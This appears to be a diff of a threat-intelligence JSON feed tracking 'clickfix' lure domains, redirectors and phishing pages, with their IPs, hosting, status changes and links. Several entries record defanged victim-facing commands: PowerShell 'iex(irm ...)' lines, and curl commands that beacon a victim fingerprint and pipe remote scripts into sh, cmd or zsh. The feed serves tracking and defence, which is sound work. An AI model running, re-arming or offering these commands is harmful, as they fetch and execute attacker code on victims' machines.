-     "ip": "2a02:4780:42:58bd:b012:8f76:884d:54a8",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-26"
-    },
-    {
-     "ip": "191.101.104.6",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "195.35.60.101",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "2a02:4780:42:9d4:d1f5:3ee2:9885:6cd2",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "2a02:4780:84:b650:b585:735f:6890:ac5",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "212.1.212.63",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "2a02:4780:43:97f:5e93:e225:f126:c547",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "2a02:4780:44:79ee:c11:c97:22d8:2b02",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-18",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "2a02:4780:84:327c:399:2068:3aad:4cbe",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-18",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "92.113.16.241",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "2a02:4780:84:7b59:dca:6356:6048:faa5",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-18",
-     "last_seen": "2026-11-19"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "visionhill.org",
-     "status": "online",
-     "first_seen": "2026-11-18",
-     "last_seen": "2026-11-28"
-    }
-   ],
-   "actor": "dprk",
-   "actor_link": "linked",
-   "commands": [
-    "curl -sL -d \"id=cc042c10-ac0d-429d-b6d1-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fvisionhill.org%2F&os=Mac%2015&lastVisitAt=2026-11-18T04%3A03%3A39.725Z&lastShellAt=2026-11-18T04%3A03%3A39.725Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
-    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=831abdcf-2db2-44f3-8fe3-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fvisionhill.org%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-18T03%3A29%3A38.411Z\"\" -d \"\"lastShellAt=2026-11-18T03%3A29%3A38.411Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
-   ],
-   "connects_to": [
-    "fingerprint-veri.info"
-   ],
-   "lure_from": [
-    "browse-cloud.codes"
-   ]
-  },
-  {
    "indicator": "visit-pompeii.com",
    "type": "domain",
    "category": "clickfix",
@@ -325151,11 +324666,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-11-27",
    "last_seen": "2026-11-28",
    "last_online": "2026-11-28",
-   "offline_since": "2026-11-28",
+   "offline_since": null,
    "url": "https://vital-data-protect.com/",
    "brand": null,
    "product": null,
@@ -326695,63 +326210,6 @@
    "lure_from": []
   },
   {
-   "indicator": "voipforme.co.za",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-10-21",
-   "last_seen": "2026-10-22",
-   "last_online": "2026-11-28",
-   "offline_since": null,
-   "url": "https://voipforme.co.za/",
-   "brand": null,
-   "product": null,
-   "hosting": "Xneelo (Pty) Ltd",
-   "dns": "host-h.net",
-   "ip": "41.203.18.86",
-   "asn": "AS37153",
-   "org": "Xneelo (Pty) Ltd - Xneelo (Pty) Ltd, ZA",
-   "country": "ZA",
-   "ips": [
-    {
-     "ip": "41.203.18.86",
-     "asn": "AS37153",
-     "org": "Xneelo (Pty) Ltd - Xneelo (Pty) Ltd, ZA",
-     "first_seen": "2026-10-21",
-     "last_seen": "2026-10-22"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "voipforme.co.za",
-     "status": "online",
-     "first_seen": "2026-10-21",
-     "last_seen": "2026-10-22"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh",
-    "(irm 'hxxps[:]//t-trustrest[.]com/ae8ouxb9gx/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex",
-    "(irm 'hxxps[:]//j7tracker[.]gb[.]net/8pchkbdes5/[id]')|iex"
-   ],
-   "connects_to": [
-    "trek-72.com",
-    "t-trustrest.com",
-    "j7tracker.gb.net",
-    "github.pw",
-    "t-trustresnew.com",
-    "trustchecknes.com"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
    "indicator": "volana.io",
    "type": "domain",
    "category": "clickfix",
@@ -327178,11 +326636,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-21",
    "last_seen": "2026-10-21",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://vptbox.eu/",
    "brand": null,
    "product": null,
@@ -327204,7 +326662,7 @@
    "hosts": [
     {
      "host": "vptbox.eu",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-21",
      "last_seen": "2026-10-21"
     }
@@ -329589,7 +329047,8 @@
    ],
    "lure_from": [
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -331097,15 +330556,16 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=c2973c1e-cd3e-4be8-9e45-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwestlegendre.com%2F&os=Mac%2015&lastVisitAt=2026-11-24T07%3A41%3A44.674Z&lastShellAt=2026-11-24T07%3A41%3A44.674Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=72ab2c61-0402-4f24-9ba0-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwestlegendre.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-24T07%3A33%3A24.411Z\"\" -d \"\"lastShellAt=2026-11-24T07%3A33%3A24.411Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
+    "curl -sL -d \"id=da1e1aec-f08e-4fd4-8dfb-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwestlegendre.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T22%3A28%3A04.886Z&lastShellAt=2026-11-28T22%3A28%3A04.886Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=a9e3564a-dfed-4510-b28f-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwestlegendre.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T21%3A48%3A43.031Z\"\" -d \"\"lastShellAt=2026-11-28T21%3A48%3A43.031Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
    ],
    "lure_from": [
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -331716,20 +331176,20 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "188.114.96.3",
+   "ip": "188.114.97.3",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
     {
-     "ip": "188.114.96.3",
+     "ip": "188.114.97.3",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-26",
      "last_seen": "2026-11-28"
     },
     {
-     "ip": "188.114.97.3",
+     "ip": "188.114.96.3",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-26",
@@ -337282,7 +336742,7 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "188.114.96.3",
+   "ip": "188.114.97.3",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
@@ -339772,18 +339232,11 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "2a06:98c1:3121::3",
+   "ip": "188.114.96.3",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
-    {
-     "ip": "104.21.74.209",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-27",
-     "last_seen": "2026-11-28"
-    },
     {
      "ip": "172.67.162.231",
      "asn": "AS13335",
@@ -339796,6 +339249,13 @@
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-26",
+     "last_seen": "2026-11-28"
+    },
+    {
+     "ip": "104.21.74.209",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-11-27",
      "last_seen": "2026-11-28"
     },
     {
@@ -341317,7 +340777,7 @@
    "product": null,
    "hosting": "ONECOM One.com A/S",
    "dns": "hostnet.nl",
-   "ip": "2a02:2350:5:10f:54:40b6:fbee:7303",
+   "ip": "77.111.243.10",
    "asn": "AS51468",
    "org": "ONECOM One.com A/S, DK",
    "country": "DK",
@@ -341431,18 +340891,11 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "104.21.59.98",
+   "ip": "2606:4700:3031::6815:3b62",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
-    {
-     "ip": "104.21.59.98",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-11-28"
-    },
     {
      "ip": "172.67.174.193",
      "asn": "AS13335",
@@ -341452,6 +340905,13 @@
     },
     {
      "ip": "2606:4700:3031::6815:3b62",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-11-26",
+     "last_seen": "2026-11-28"
+    },
+    {
+     "ip": "104.21.59.98",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-26",
@@ -344065,11 +343525,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-11-18",
    "last_seen": "2026-11-28",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://zionwebmedia.com/",
    "brand": "Meta",
    "product": "Instagram",
